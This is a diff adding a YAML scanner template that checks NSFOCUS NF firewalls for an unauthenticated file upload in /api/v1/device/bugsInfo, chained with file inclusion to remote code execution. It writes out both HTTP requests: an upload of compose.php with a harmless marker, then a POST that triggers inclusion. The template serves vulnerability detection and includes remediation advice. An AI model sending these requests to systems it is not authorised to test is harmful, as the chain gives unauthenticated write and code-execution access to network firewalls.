@@ -1,0 +1,89 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0512
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /api/v1/device/bugsInfo
+    Headers: 'Content-Type: multipart/form-data; boundary=TssPocBoundary'
+    PostData: "--TssPocBoundary\r\nContent-Disposition: form-data; name=\"file\"; filename=\"compose.php\"\r\nContent-Type: application/octet-stream\r\n\r\nTSSNF12345\r\n--TssPocBoundary--\r\n"
+    AdditionalParams: ""
+    Remark: 上传纯文本标记的 PHP 文件（内容不含任何代码，仅标记串），验证是否未鉴权任意写入
+    ExecuteCondition: ""
+  - Method: POST
+    Url: /mail/include/header_main.php
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: cmd=tsstest
+    AdditionalParams: ""
+    Remark: 触发对上传文件的包含执行，验证响应中的标记串
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: TSSNF12345
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "9.8"
+Fingerprint: NSFOCUS
+Lang:
+  - php
+Tech:
+  - nsfocus
+Tags:
+  - rce
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 绿盟 NF 下一代防火墙 bugsInfo 任意文件上传
+    Description: |-
+      绿盟 NF 下一代防火墙的 /api/v1/device/bugsInfo 接口未鉴权且任意文件上传（文件名/类型
+      不校验），上传的 PHP 文件可被 /mail/include/header_main.php 包含执行，形成 RCE 链。
+      （**上传+包含两步验证**）：① 上传内容为**纯文本标记** TSSNF12345（不含任何 PHP 代码，
+      PHP 引擎对非代码内容原样输出）；② POST header_main.php 触发包含，响应命中标记串即判定；
+      命中后请人工删除上传的 compose.php（本模版不写可执行代码、不删除既有文件）。
+      已知边界：包含路径与版本相关，第二步不触发即判不命中（宁漏报不误报）。
+    Solution: 升级绿盟 NF 到官方修复版本；bugsInfo 接口增加鉴权与文件类型校验；清理 mail/include 目录可疑文件（含本模版写入的 compose.php）。
+    AffectedProducts: 绿盟 NF 下一代防火墙
+  en:
+    Name: NSFOCUS NF bugsInfo Arbitrary File Upload
+    Description: |-
+      The /api/v1/device/bugsInfo endpoint of the NSFOCUS NF next-generation firewall is
+      unauthenticated with unrestricted file upload; the uploaded PHP can be included and executed by
+      /mail/include/header_main.php, forming an RCE chain.
+      Judgment basis (**upload + include two-step verification**): (1) upload a **plain-text marker** TSSNF12345
+      (no PHP code — the PHP engine echoes non-code content verbatim); (2) POST header_main.php to trigger the
+      inclusion — the marker in the response confirms it; delete the uploaded compose.php manually after a hit
+      (this template writes no executable code and removes nothing).
+      Known limitations: the include path varies by version; no trigger on step 2 means no match (prefer misses
+      over false positives).
+    Solution: Upgrade NSFOCUS NF to the official fixed version; add authentication and file-type validation to bugsInfo; clean suspicious files under mail/include (including the compose.php written here).
+    AffectedProducts: NSFOCUS NF next-generation firewall
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
